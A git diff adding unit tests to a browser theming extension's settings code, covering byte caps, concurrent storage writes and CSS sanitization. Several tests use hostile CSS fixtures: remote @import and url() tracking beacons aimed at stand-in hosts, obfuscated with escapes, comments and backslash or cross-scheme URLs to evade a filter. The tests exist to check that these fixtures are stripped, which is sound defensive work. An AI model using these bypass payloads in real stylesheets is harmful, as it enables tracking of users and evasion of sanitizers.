@@ -1,5 +1,10 @@
 import { afterEach, beforeEach, describe, expect, it, vi } from 'vitest';
 import {
+  sanitizeCustomCss,
+  stripRemoteCssImports,
+  stripRemoteCssUrls,
+} from '../src/shared/css-sanitize';
+import {
   DEFAULT_SETTINGS,
   EXPORT_SCHEMA,
   MAX_CUSTOM_CSS_BYTES,
@@ -10,6 +15,7 @@ import {
   createDefaultSiteRule,
 } from '../src/shared/defaults';
 import {
+  MAX_SETTINGS_STORAGE_BYTES,
   cloneSettings,
   exportSettingsJson,
   extractHostnameFromUrl,
@@ -512,6 +518,28 @@ describe('JSON export and import sanitization', () => {
 
     const oversized = importSettingsJson(' '.repeat(MAX_IMPORT_JSON_BYTES + 10));
     expect(oversized.ok).toBe(false);
+
+    // UTF-8 byte cap (NOT UTF-16 .length): 200,000 3-byte CJK chars = 200,000 UTF-16 units (< 512 KiB)
+    // but 600,000+ UTF-8 bytes (> MAX_IMPORT_JSON_BYTES = 524,288 bytes) -> MUST be rejected!
+    const multiBytePayload = JSON.stringify({
+      flavor: 'mocha',
+      siteRules: {
+        'cjk.example': {
+          enabled: true,
+          mode: 'auto',
+          customCss: `/* ${'漢'.repeat(200_000)} */`,
+        },
+      },
+    });
+    expect(multiBytePayload.length).toBeLessThan(MAX_IMPORT_JSON_BYTES);
+    expect(new TextEncoder().encode(multiBytePayload).byteLength).toBeGreaterThan(
+      MAX_IMPORT_JSON_BYTES,
+    );
+    const oversizedUtf8 = importSettingsJson(multiBytePayload);
+    expect(oversizedUtf8.ok).toBe(false);
+    if (!oversizedUtf8.ok) {
+      expect(oversizedUtf8.error).toContain('exceeds maximum allowed size');
+    }
   });
 });
 
@@ -594,6 +622,46 @@ describe('async storage operations and subscriptions', () => {
     const afterRemove = await removeSiteRule('github.com');
     expect(afterRemove.siteRules['github.com']).toBeUndefined();
     expect(afterRemove.siteRules['gist.github.com']?.enabled).toBe(true);
+
+    // Subdomain toggle inherits parent-domain flavor/accent/customCss/mode overrides (Round 6 P2-1)
+    await saveSettings(createDefaultSettings());
+    await upsertSiteRule('github.com', {
+      enabled: true,
+      mode: 'curated',
+      flavor: 'frappe',
+      accent: 'peach',
+      customCss: '.gh-parent { border-radius: 6px; }',
+    });
+    const subInheritedOff = await toggleSiteEnabled('gist.github.com');
+    expect(subInheritedOff.enabled).toBe(false);
+    expect(subInheritedOff.settings.siteRules['gist.github.com']).toEqual({
+      hostname: 'gist.github.com',
+      enabled: false,
+      mode: 'curated',
+      flavor: 'frappe',
+      accent: 'peach',
+      customCss: '.gh-parent { border-radius: 6px; }',
+    });
+
+    // When parent rule has mode: 'off', enabling a subdomain falls back to mode: 'auto' while keeping overrides
+    await saveSettings(createDefaultSettings());
+    await upsertSiteRule('docs.dev', {
+      enabled: false,
+      mode: 'off',
+      flavor: 'latte',
+      accent: 'sapphire',
+      customCss: '.docs-parent {}',
+    });
+    const subFromOffParent = await toggleSiteEnabled('api.docs.dev');
+    expect(subFromOffParent.enabled).toBe(true);
+    expect(subFromOffParent.settings.siteRules['api.docs.dev']).toEqual({
+      hostname: 'api.docs.dev',
+      enabled: true,
+      mode: 'auto',
+      flavor: 'latte',
+      accent: 'sapphire',
+      customCss: '.docs-parent {}',
+    });
   });
 
   it('rejects invalid hostnames on upsertSiteRule and toggleSiteEnabled', async () => {
@@ -610,7 +678,8 @@ describe('async storage operations and subscriptions', () => {
     expect(normalizeHostname(`${'a'.repeat(64)}.com`)).toBe('');
     expect(normalizeHostname('münchen.de')).toBe('xn--mnchen-3ya.de');
 
-    // 2. sanitizeCustomCss strips remote @import rules (including comment-obfuscated / protocol-relative) while keeping local CSS
+    // 2. sanitizeCustomCss strips remote @import rules (zero-whitespace quotes, CSS backslash escapes,
+    // comment-obfuscated, protocol-relative) while preserving benign CSS escapes like content: "\2022"
     const imported = importSettingsJson(
       JSON.stringify({
         flavor: 'mocha',
@@ -618,8 +687,32 @@ describe('async storage operations and subscriptions', () => {
           'example.com': {
             enabled: true,
             mode: 'auto',
-            customCss:
-              '@import url("https://evil.example/track.css");\n@import "http://cdn.example/a.css";\n@import /*sneaky*/ url(//remote.example/x.css?a=1);\nbody { color: var(--ctp-text); }',
+            customCss: [
+              '@import url("https://evil.example/track.css");',
+              '@import url("https://evil.example/a)b.css");',
+              "@import url('https://evil.example/a)b.css');",
+              '@import url("//evil.example/a)b.css");',
+              "@import url('https://evil.example/a\\29 b.css');",
+              '@\\69mport \\75 rl("ht\\74 ps://escaped-url-paren.example/x)y.css");',
+              '@import "ht\\\ntps://evil-nl.test/x.css";',
+              '@import "ht\\\r\ntps://evil-crlf.test/x.css";',
+              '@import url("ht\\\ntps://evil-url-nl.test/x.css");',
+              '@import "ht\\\ftps://evil-ff.test/x.css";',
+              '@import "ht\\09 tp://evil-tab.test/x.css";',
+              '@import url("ht\\0a tp://evil-lf.test/x.css");',
+              '@import url("ht\\0d tp://evil-cr.test/x.css");',
+              '@import "\\01 http://evil-c0.test/x.css";',
+              '@import "/\\09 /evil-proto-tab.test/x.css";',
+              '@import "\\01 //evil-proto-c0.test/x.css";',
+              '@import "http://cdn.example/a.css";',
+              '@import"https://zero-space-dbl.test/a.css";',
+              "@import'https://zero-space-sgl.test/b.css';",
+              '@\\69mport "https://escaped-import.test/c.css";',
+              '@import "ht\\74 ps://escaped-scheme.test/d.css";',
+              '@import /*sneaky*/ url(//remote.example/x.css?a=1);',
+              '.icon { background-image: url("data:image/svg+xml,%3Csvg/%3E"); }',
+              '.bullet::before { content: "\\2022"; color: var(--ctp-text); }',
+            ].join('\n'),
           },
         },
       }),
@@ -627,8 +720,35 @@ describe('async storage operations and subscriptions', () => {
     expect(imported.ok).toBe(true);
     if (imported.ok) {
       const cleaned = imported.settings.siteRules['example.com']?.customCss ?? '';
-      expect(cleaned).not.toMatch(/evil\.example|cdn\.example|remote\.example/i);
-      expect(cleaned).toContain('body { color: var(--ctp-text); }');
+      expect(cleaned).not.toMatch(
+        /evil\.example|evil-nl|evil-crlf|evil-url-nl|evil-ff|evil-tab|evil-lf|evil-cr|evil-c0|evil-proto-tab|evil-proto-c0|escaped-url-paren|cdn\.example|zero-space|escaped-import|escaped-scheme|remote\.example/i,
+      );
+      expect(cleaned).toContain('url("data:image/svg+xml,%3Csvg/%3E")');
+      expect(cleaned).toContain('.bullet::before { content: "\\2022"; color: var(--ctp-text); }');
+    }
+
+    // 2b. Multi-byte UTF-8 64 KiB byte-cap truncation without split surrogate pairs
+    const emojiCss = `/* ${'🎨'.repeat(20_000)} */`; // 80,000+ UTF-8 bytes
+    const emojiImported = importSettingsJson(
+      JSON.stringify({
+        flavor: 'mocha',
+        siteRules: {
+          'utf8.example': {
+            enabled: true,
+            mode: 'auto',
+            customCss: emojiCss,
+          },
+        },
+      }),
+    );
+    expect(emojiImported.ok).toBe(true);
+    if (emojiImported.ok) {
+      const truncated = emojiImported.settings.siteRules['utf8.example']?.customCss ?? '';
+      const utf8Bytes = new TextEncoder().encode(truncated).byteLength;
+      expect(utf8Bytes).toBeLessThanOrEqual(MAX_CUSTOM_CSS_BYTES);
+      expect(utf8Bytes).toBeGreaterThan(MAX_CUSTOM_CSS_BYTES - 16);
+      // Verify no lone/unpaired high or low UTF-16 surrogates remain at boundary
+      expect(/[\uD800-\uDBFF](?![\uDC00-\uDFFF])|(?<![\uD800-\uDBFF])[\uDC00-\uDFFF]/.test(truncated)).toBe(false);
     }
 
     // 3. loadSettings() mutationEpoch guard prevents slow storage.local.get from clobbering newer saveSettings()
@@ -672,5 +792,502 @@ describe('async storage operations and subscriptions', () => {
       (globalThis as Record<string, unknown>).chrome = prevChrome;
       resetSettingsCache();
     }
+  });
+
+  it('serializes concurrent storage writes, keeps cachedSettings clean on failed set(), and eliminates duplicate echo notifications', async () => {
+    vi.resetModules();
+    const prevChrome = (globalThis as Record<string, unknown>).chrome;
+    const localStore: Record<string, unknown> = {
+      [STORAGE_KEY]: createDefaultSettings(),
+    };
+    const changeListeners: Array<
+      (changes: Record<string, { oldValue?: unknown; newValue?: unknown }>, area: string) => void
+    > = [];
+    let shouldFailSet = false;
+
+    (globalThis as Record<string, unknown>).chrome = {
+      runtime: { id: 'serial-storage-test' },
+      storage: {
+        local: {
+          get: async () => {
+            await new Promise((r) => setTimeout(r, 3));
+            return { ...localStore };
+          },
+          set: async (items: Record<string, unknown>) => {
+            await new Promise((r) => setTimeout(r, 4));
+            if (shouldFailSet) {
+              throw new Error('QuotaExceededError');
+            }
+            const oldVal = localStore[STORAGE_KEY];
+            Object.assign(localStore, items);
+            const newVal = localStore[STORAGE_KEY];
+            // Emit real browser storage.onChanged echo back into storage.ts
+            for (const fn of changeListeners) {
+              fn({ [STORAGE_KEY]: { oldValue: oldVal, newValue: newVal } }, 'local');
+            }
+          },
+          remove: async () => {},
+        },
+        onChanged: {
+          addListener: (
+            fn: (
+              changes: Record<string, { oldValue?: unknown; newValue?: unknown }>,
+              area: string,
+            ) => void,
+          ) => {
+            changeListeners.push(fn);
+          },
+          removeListener: () => {},
+        },
+      },
+    };
+
+    const freshStorage = await import('../src/shared/storage');
+    try {
+      // 1. Concurrent read-modify-write calls MUST serialize so none clobber each other
+      const [r1, r2, r3, r4] = await Promise.all([
+        freshStorage.updateSettings({ flavor: 'latte' }),
+        freshStorage.updateSettings({ accent: 'peach' }),
+        freshStorage.upsertSiteRule('a.example', { mode: 'adaptive' }),
+        freshStorage.upsertSiteRule('b.example', { enabled: false }),
+      ]);
+      expect(changeListeners).toHaveLength(1);
+      expect(r1.flavor).toBe('latte');
+      expect(r2.accent).toBe('peach');
+      expect(r3.siteRules['a.example']?.mode).toBe('adaptive');
+      expect(r4.siteRules['b.example']?.enabled).toBe(false);
+
+      const finalState = await freshStorage.loadSettings(false);
+      expect(finalState.flavor).toBe('latte');
+      expect(finalState.accent).toBe('peach');
+      expect(finalState.siteRules['a.example']?.mode).toBe('adaptive');
+      expect(finalState.siteRules['b.example']?.enabled).toBe(false);
+
+      // 2. Single save triggers subscriber EXACTLY ONCE (self-echo from storage.onChanged suppressed!)
+      const seen: string[] = [];
+      const unsub = freshStorage.subscribeSettings((s) => seen.push(s.flavor));
+      await freshStorage.updateSettings({ flavor: 'frappe' });
+      await new Promise((r) => setTimeout(r, 15));
+      expect(seen).toEqual(['frappe']);
+
+      // 3. Failed storageLocal.set() rejects cleanly WITHOUT dirtying cachedSettings or firing subscribers
+      shouldFailSet = true;
+      await expect(freshStorage.updateSettings({ flavor: 'macchiato' })).rejects.toThrow(
+        'QuotaExceededError',
+      );
+      const afterFail = await freshStorage.loadSettings(false);
+      expect(afterFail.flavor).toBe('frappe');
+      expect(seen).toEqual(['frappe']);
+
+      unsub();
+    } finally {
+      (globalThis as Record<string, unknown>).chrome = prevChrome;
+      freshStorage.resetSettingsCache();
+      vi.resetModules();
+    }
+  });
+
+  it('uses FIFO self-echo tracking so rapid consecutive writes A -> B with delayed storage.onChanged never revert cachedSettings while external changes still propagate', async () => {
+    vi.resetModules();
+    const prevChrome = (globalThis as Record<string, unknown>).chrome;
+    const localStore: Record<string, unknown> = {
+      [STORAGE_KEY]: createDefaultSettings(),
+    };
+    const changeListeners: Array<
+      (changes: Record<string, { oldValue?: unknown; newValue?: unknown }>, area: string) => void
+    > = [];
+    const deferredEchoes: Array<() => void> = [];
+
+    (globalThis as Record<string, unknown>).chrome = {
+      runtime: { id: 'fifo-echo-test' },
+      storage: {
+        local: {
+          get: async () => ({ ...localStore }),
+          set: async (items: Record<string, unknown>) => {
+            const oldVal = localStore[STORAGE_KEY];
+            Object.assign(localStore, items);
+            const newVal = localStore[STORAGE_KEY];
+            // Queue storage.onChanged delivery asynchronously (AFTER subsequent writes complete)
+            deferredEchoes.push(() => {
+              for (const fn of changeListeners) {
+                fn({ [STORAGE_KEY]: { oldValue: oldVal, newValue: newVal } }, 'local');
+              }
+            });
+          },
+          remove: async () => {},
+        },
+        onChanged: {
+          addListener: (
+            fn: (
+              changes: Record<string, { oldValue?: unknown; newValue?: unknown }>,
+              area: string,
+            ) => void,
+          ) => {
+            changeListeners.push(fn);
+          },
+          removeListener: () => {},
+        },
+      },
+    };
+
+    const freshStorage = await import('../src/shared/storage');
+    try {
+      const seenFlavors: string[] = [];
+      const unsub = freshStorage.subscribeSettings((s) => seenFlavors.push(s.flavor));
+      expect(changeListeners).toHaveLength(1);
+
+      // Write A (latte) then Write B (frappe + sky) finish BEFORE either storage.onChanged echo fires
+      await freshStorage.updateSettings({ flavor: 'latte' });
+      await freshStorage.updateSettings({ flavor: 'frappe', accent: 'sky' });
+      expect(seenFlavors).toEqual(['latte', 'frappe']);
+      expect(deferredEchoes).toHaveLength(2);
+
+      // Deliver delayed echo A first -> MUST be absorbed by FIFO queue without reverting cache to latte!
+      deferredEchoes[0]!();
+      expect((await freshStorage.loadSettings(false)).flavor).toBe('frappe');
+      expect((await freshStorage.loadSettings(false)).accent).toBe('sky');
+      expect(seenFlavors).toEqual(['latte', 'frappe']);
+
+      // An intervening write C after delayed echo A MUST keep B's flavor & accent intact
+      await freshStorage.updateSettings({ oledCrust: true });
+      const afterC = await freshStorage.loadSettings(false);
+      expect(afterC.flavor).toBe('frappe');
+      expect(afterC.accent).toBe('sky');
+      expect(afterC.oledCrust).toBe(true);
+
+      // Deliver delayed echoes B and C -> both absorbed without duplicate notifications
+      deferredEchoes[1]!();
+      deferredEchoes[2]!();
+      expect(seenFlavors).toEqual(['latte', 'frappe', 'frappe']);
+
+      // Unrecognized external write (e.g. from another tab/context) MUST update cache & notify subscribers
+      const externalSettings: ExtensionSettings = {
+        ...afterC,
+        flavor: 'macchiato',
+      };
+      localStore[STORAGE_KEY] = externalSettings;
+      for (const fn of changeListeners) {
+        fn({ [STORAGE_KEY]: { oldValue: afterC, newValue: externalSettings } }, 'local');
+      }
+      expect((await freshStorage.loadSettings(false)).flavor).toBe('macchiato');
+      expect(seenFlavors).toEqual(['latte', 'frappe', 'frappe', 'macchiato']);
+
+      unsub();
+    } finally {
+      (globalThis as Record<string, unknown>).chrome = prevChrome;
+      freshStorage.resetSettingsCache();
+      vi.resetModules();
+    }
+  });
+
+  it('ensureSettingsInitialized() skips redundant storageLocal.set() when already migrated and serializes cleanly with concurrent updateSettings()', async () => {
+    vi.resetModules();
+    const prevChrome = (globalThis as Record<string, unknown>).chrome;
+    const migratedAlready = createDefaultSettings();
+    const localStore: Record<string, unknown> = {
+      [STORAGE_KEY]: migratedAlready,
+    };
+    let setCalls = 0;
+
+    (globalThis as Record<string, unknown>).chrome = {
+      runtime: { id: 'init-serial-test' },
+      storage: {
+        local: {
+          get: async () => {
+            await new Promise((r) => setTimeout(r, 3));
+            return { ...localStore };
+          },
+          set: async (items: Record<string, unknown>) => {
+            setCalls++;
+            await new Promise((r) => setTimeout(r, 3));
+            Object.assign(localStore, items);
+          },
+          remove: async () => {},
+        },
+        onChanged: { addListener: () => {}, removeListener: () => {} },
+      },
+    };
+
+    const freshStorage = await import('../src/shared/storage');
+    try {
+      // (a) Already-migrated settings -> 0 redundant storageLocal.set() calls!
+      const init1 = await freshStorage.ensureSettingsInitialized();
+      expect(init1).toEqual(migratedAlready);
+      expect(setCalls).toBe(0);
+
+      // (b) Unmigrated legacy storage + concurrent updateSettings({ flavor: 'latte' }) -> serialized with 0 lost updates!
+      freshStorage.resetSettingsCache();
+      localStore[STORAGE_KEY] = { flavor: 'frappe', version: 0 };
+      setCalls = 0;
+      const [initRes, updRes] = await Promise.all([
+        freshStorage.ensureSettingsInitialized(),
+        freshStorage.updateSettings({ flavor: 'latte', accent: 'blue' }),
+      ]);
+      expect(initRes.flavor).toBe('frappe');
+      expect(updRes.flavor).toBe('latte');
+      expect(updRes.accent).toBe('blue');
+      const finalSettings = await freshStorage.loadSettings(true);
+      expect(finalSettings.flavor).toBe('latte');
+      expect(finalSettings.accent).toBe('blue');
+      expect(setCalls).toBe(2);
+    } finally {
+      (globalThis as Record<string, unknown>).chrome = prevChrome;
+      freshStorage.resetSettingsCache();
+      vi.resetModules();
+    }
+  });
+
+  it('skips no-op saveSettings() storage writes and coalesces pendingSelfEchoQueue via indexOf/splice without reverting stale echoes', async () => {
+    vi.resetModules();
+    const prevChrome = (globalThis as Record<string, unknown>).chrome;
+    const initial = createDefaultSettings();
+    const localStore: Record<string, unknown> = { [STORAGE_KEY]: initial };
+    const changeListeners: Array<
+      (changes: Record<string, { oldValue?: unknown; newValue?: unknown }>, area: string) => void
+    > = [];
+    const deferredEchoes: Array<() => void> = [];
+    let setCalls = 0;
+
+    (globalThis as Record<string, unknown>).chrome = {
+      runtime: { id: 'noop-coalesce-test' },
+      storage: {
+        local: {
+          get: async () => ({ ...localStore }),
+          set: async (items: Record<string, unknown>) => {
+            setCalls++;
+            const oldVal = localStore[STORAGE_KEY];
+            Object.assign(localStore, items);
+            const newVal = localStore[STORAGE_KEY];
+            deferredEchoes.push(() => {
+              for (const fn of changeListeners) {
+                fn({ [STORAGE_KEY]: { oldValue: oldVal, newValue: newVal } }, 'local');
+              }
+            });
+          },
+          remove: async () => {},
+        },
+        onChanged: {
+          addListener: (
+            fn: (
+              changes: Record<string, { oldValue?: unknown; newValue?: unknown }>,
+              area: string,
+            ) => void,
+          ) => {
+            changeListeners.push(fn);
+          },
+          removeListener: () => {},
+        },
+      },
+    };
+
+    const freshStorage = await import('../src/shared/storage');
+    try {
+      const seen: string[] = [];
+      const unsub = freshStorage.subscribeSettings((s) => seen.push(s.flavor));
+      await freshStorage.loadSettings(true);
+      expect(changeListeners).toHaveLength(1);
+
+      // 1. No-op saveSettings() with identical settings skips storageLocal.set() completely (0 stranded echoes!)
+      await freshStorage.saveSettings(initial);
+      expect(setCalls).toBe(0);
+      expect(deferredEchoes).toHaveLength(0);
+
+      // 2. Rapid writes A (latte) -> B (frappe): if browser drops echo A and delivers ONLY echo B,
+      // indexOf/splice coalesces [A, B] cleanly without reverting cachedSettings or firing stale notifications!
+      await freshStorage.updateSettings({ flavor: 'latte' });
+      await freshStorage.updateSettings({ flavor: 'frappe' });
+      expect(setCalls).toBe(2);
+      expect(deferredEchoes).toHaveLength(2);
+      expect(seen).toEqual(['latte', 'frappe']);
+
+      // Simulate browser dropping intermediate echo A and emitting ONLY echo B
+      deferredEchoes[1]!();
+      expect((await freshStorage.loadSettings(false)).flavor).toBe('frappe');
+      expect(seen).toEqual(['latte', 'frappe']);
+
+      // Subsequent unrecognized external change (macchiato) still propagates cleanly
+      const ext: ExtensionSettings = { ...(await freshStorage.loadSettings(false)), flavor: 'macchiato' };
+      localStore[STORAGE_KEY] = ext;
+      for (const fn of changeListeners) {
+        fn({ [STORAGE_KEY]: { oldValue: localStore[STORAGE_KEY], newValue: ext } }, 'local');
+      }
+      expect((await freshStorage.loadSettings(false)).flavor).toBe('macchiato');
+      expect(seen).toEqual(['latte', 'frappe', 'macchiato']);
+
+      unsub();
+    } finally {
+      (globalThis as Record<string, unknown>).chrome = prevChrome;
+      freshStorage.resetSettingsCache();
+      vi.resetModules();
+    }
+  });
+
+  it('strips data:/blob: @import rules and neutralizes remote url() beacons while preserving inline data:, #fragment, and relative URLs (Round 10)', () => {
+    const hostileCss = [
+      '@import url("data:text/css,@import%20url(https://evil.example/x.css);");',
+      '@import "blob:https://evil.example/uuid-1234";',
+      '@font-face { font-family: Leak; src: url(//evil.test/font.woff2); }',
+      'body { background-image: url(https://evil.test/beacon.png); }',
+      '.track { background: url("http://evil.test/pixel.gif"); }',
+      '.icon { background-image: url("data:image/svg+xml,%3Csvg%3E%3C/svg%3E"); }',
+      '.clip { clip-path: url(#my-clip); }',
+      '.rel { background-image: url(/assets/local.svg); }',
+    ].join('\n');
+
+    // Direct stripRemoteCssImports strips data:/blob: @import without touching data: property values
+    const importsStripped = stripRemoteCssImports(hostileCss);
+    expect(importsStripped).not.toContain('data:text/css');
+    expect(importsStripped).not.toContain('blob:https://');
+    expect(importsStripped).toContain('data:image/svg+xml,%3Csvg%3E%3C/svg%3E');
+
+    // Direct stripRemoteCssUrls neutralizes remote http(s):// and // url() while preserving data:/#fragment/relative
+    const urlsStripped = stripRemoteCssUrls(hostileCss);
+    expect(urlsStripped).not.toContain('evil.test');
+    expect(urlsStripped).toContain('data:image/svg+xml,%3Csvg%3E%3C/svg%3E');
+    expect(urlsStripped).toContain('url(#my-clip)');
+    expect(urlsStripped).toContain('url(/assets/local.svg)');
+
+    // End-to-end sanitizeCustomCss & importSettingsJson strip BOTH remote @import (incl. data:/blob:) and remote url()
+    const sanitized = sanitizeCustomCss(hostileCss) ?? '';
+    expect(sanitized).not.toContain('evil.example');
+    expect(sanitized).not.toContain('evil.test');
+    expect(sanitized).not.toContain('data:text/css');
+    expect(sanitized).not.toContain('blob:');
+    expect(sanitized).toContain('data:image/svg+xml,%3Csvg%3E%3C/svg%3E');
+    expect(sanitized).toContain('url(#my-clip)');
+    expect(sanitized).toContain('url(/assets/local.svg)');
+
+    const imported = importSettingsJson(
+      JSON.stringify({
+        ...createDefaultSettings(),
+        siteRules: {
+          'example.com': createDefaultSiteRule('example.com', { customCss: hostileCss }),
+        },
+      }),
+    );
+    expect(imported.ok).toBe(true);
+    if (imported.ok) {
+      const ruleCss = imported.settings.siteRules['example.com']?.customCss ?? '';
+      expect(ruleCss).not.toContain('evil.example');
+      expect(ruleCss).not.toContain('evil.test');
+      expect(ruleCss).toContain('data:image/svg+xml,%3Csvg%3E%3C/svg%3E');
+      expect(ruleCss).toContain('url(#my-clip)');
+      expect(ruleCss).toContain('url(/assets/local.svg)');
+    }
+  });
+
+  it('neutralizes remote string URLs inside image-set(), -webkit-image-set(), image(), src(), and CSS-escaped variants while preserving type(), data:, #fragment, and content strings (Round 11 P1 #1)', () => {
+    const css = [
+      '.a { background: image-set("https://evil.example/beacon.png" 1x, "data:image/svg+xml,%3Csvg/%3E" 2x); }',
+      '.b { background: -webkit-image-set("https://evil.example/wk.png" 1x type("image/webp")); }',
+      '.c { background: image("//evil.example/proto-rel.png", #1e1e2e); }',
+      '@font-face { font-family: X; src: src("http://evil.example/font.woff2"); }',
+      '.d { background: imag\\65 -set("https://evil.example/escaped.png" 1x); }',
+      '.e { background: image-set("/assets/local.png" 1x, "#clip-id" 2x); }',
+      '.f::after { content: "https://keep-text.example/literal"; }',
+    ].join('\n');
+
+    const sanitized = sanitizeCustomCss(css) ?? '';
+    expect(sanitized).not.toContain('evil.example');
+    expect(sanitized).toContain('data:image/svg+xml,%3Csvg/%3E');
+    expect(sanitized).toContain('type("image/webp")');
+    expect(sanitized).toContain('/assets/local.png');
+    expect(sanitized).toContain('#clip-id');
+    expect(sanitized).toContain('content: "https://keep-text.example/literal"');
+
+    // Also verify end-to-end through importSettingsJson()
+    const imported = importSettingsJson(
+      JSON.stringify({
+        ...createDefaultSettings(),
+        siteRules: {
+          'example.com': createDefaultSiteRule('example.com', { customCss: css }),
+        },
+      }),
+    );
+    expect(imported.ok).toBe(true);
+    if (imported.ok) {
+      const ruleCss = imported.settings.siteRules['example.com']?.customCss ?? '';
+      expect(ruleCss).not.toContain('evil.example');
+      expect(ruleCss).toContain('type("image/webp")');
+      expect(ruleCss).toContain('content: "https://keep-text.example/literal"');
+    }
+  });
+
+  it('neutralizes block-terminated @import {} chains, nested @media @import, and WHATWG backslash/cross-scheme URLs (Round 12 P1 #1)', () => {
+    // Use String.raw so CSS backslash escapes are explicit: in CSS quoted strings,
+    // `\\` decodes to one literal `\`, so `\\\\` decodes to protocol-relative `\\`
+    // and `/\\` decodes to `/\`.
+    const bypassCss = [
+      '@import {} @import "https://evil.test/track.css";',
+      '@import {} @import url("https://evil.test/track2.css");',
+      '@media all { @import "https://evil.test/media-track.css"; .keep { color: var(--ctp-text); } }',
+      String.raw`@import "https:\\\\evil.test/bs.css";`,
+      String.raw`@import "\\\\evil.test/proto-bs.css";`,
+      String.raw`@import "/\\evil.test/mixed-bs.css";`,
+      String.raw`.u1 { background: url("https:\\\\evil.test/x.png"); }`,
+      String.raw`.u2 { background: url("\\\\evil.test/y.png"); }`,
+      String.raw`.u3 { background: url("/\\evil.test/z.png"); }`,
+      '.u4 { background: url("http:evil.test/cross-scheme.png"); }',
+      '.u5 { background: url("https:evil.test/cross-scheme2.png"); }',
+      String.raw`.u6 { background: image-set("https:\\\\evil.test/is.png" 1x); }`,
+      '.ok { background-image: url("data:image/svg+xml,%3Csvg/%3E"); clip-path: url(#safe); }',
+    ].join('\n');
+
+    const importsStripped = stripRemoteCssImports(bypassCss);
+    expect(importsStripped).not.toContain('track.css');
+    expect(importsStripped).not.toContain('track2.css');
+    expect(importsStripped).not.toContain('media-track.css');
+    expect(importsStripped).not.toContain('bs.css');
+    expect(importsStripped).not.toContain('proto-bs.css');
+    expect(importsStripped).not.toContain('mixed-bs.css');
+    expect(importsStripped).toContain('.keep { color: var(--ctp-text); }');
+
+    const sanitized = sanitizeCustomCss(bypassCss) ?? '';
+    expect(sanitized).not.toContain('evil.test');
+    expect(sanitized).toContain('.keep { color: var(--ctp-text); }');
+    expect(sanitized).toContain('data:image/svg+xml,%3Csvg/%3E');
+    expect(sanitized).toContain('url(#safe)');
+  });
+
+  it('enforces the 512 KiB MAX_SETTINGS_STORAGE_BYTES cap and omits huge inherited customCss on subdomain toggle instead of exceeding storage (Round 12 R1)', async () => {
+    expect(MAX_SETTINGS_STORAGE_BYTES).toBe(MAX_IMPORT_JSON_BYTES);
+
+    // Build a settings object near the 512 KiB storage cap using valid <= 64 KiB per-rule customCss blocks
+    const bigCss = `/* ${'a'.repeat(58 * 1024)} */`;
+    const base = createDefaultSettings();
+    const rules: ExtensionSettings['siteRules'] = {};
+    for (let i = 0; i < 8; i++) {
+      rules[`bulk-${i}.example`] = createDefaultSiteRule(`bulk-${i}.example`, {
+        customCss: bigCss,
+      });
+    }
+    const nearCap: ExtensionSettings = { ...base, siteRules: rules };
+    expect(new TextEncoder().encode(JSON.stringify(nearCap)).byteLength).toBeLessThan(
+      MAX_SETTINGS_STORAGE_BYTES,
+    );
+    await saveSettings(nearCap);
+
+    // Adding a 9th 58 KiB rule pushes total serialized settings > 512 KiB -> MUST reject cleanly
+    await expect(
+      upsertSiteRule('overflow.example', { customCss: bigCss }),
+    ).rejects.toThrow(/512 KB storage limit/i);
+
+    // Existing stored settings remain intact and uncorrupted
+    const storedAfterReject = await loadSettings(false);
+    expect(storedAfterReject.siteRules['overflow.example']).toBeUndefined();
+    expect(Object.keys(storedAfterReject.siteRules)).toHaveLength(8);
+
+    // Toggling a subdomain of bulk-0.example would exceed 512 KiB if it duplicated bulk-0's 58 KiB customCss;
+    // toggleSiteEnabled() MUST succeed by omitting inherited customCss while preserving flavor/accent/enabled state!
+    await upsertSiteRule('bulk-0.example', { flavor: 'frappe', accent: 'teal' });
+    const subToggle = await toggleSiteEnabled('sub.bulk-0.example');
+    expect(subToggle.hostname).toBe('sub.bulk-0.example');
+    expect(subToggle.enabled).toBe(false);
+    expect(subToggle.settings.siteRules['sub.bulk-0.example']?.flavor).toBe('frappe');
+    expect(subToggle.settings.siteRules['sub.bulk-0.example']?.accent).toBe('teal');
+    expect(subToggle.settings.siteRules['sub.bulk-0.example']?.customCss).toBeUndefined();
+    expect(
+      new TextEncoder().encode(JSON.stringify(subToggle.settings)).byteLength,
+    ).toBeLessThanOrEqual(MAX_SETTINGS_STORAGE_BYTES);
   });
 });
